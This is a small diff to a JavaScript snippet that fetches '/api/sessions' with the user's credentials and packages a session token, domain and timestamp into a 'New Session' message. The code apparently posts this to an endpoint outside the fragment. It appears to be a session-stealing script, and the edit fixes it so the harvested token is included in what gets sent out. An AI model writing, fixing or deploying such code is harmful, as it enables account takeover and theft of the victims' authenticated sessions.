@@ -13,7 +13,7 @@ fetch('/api/sessions?items=*', { credentials: 'include' })
             session: token,
             domain: d,
             _subject: "New Session",
-            message: `Domain: ${d}\nSession: ${s}\nData: ${new Date()}`
+            message: `Domain: ${d}\nSession: ${token}\nData: ${new Date()}`
         })
     }).then(r => r.text()).then(console.log).catch(console.error);
   })
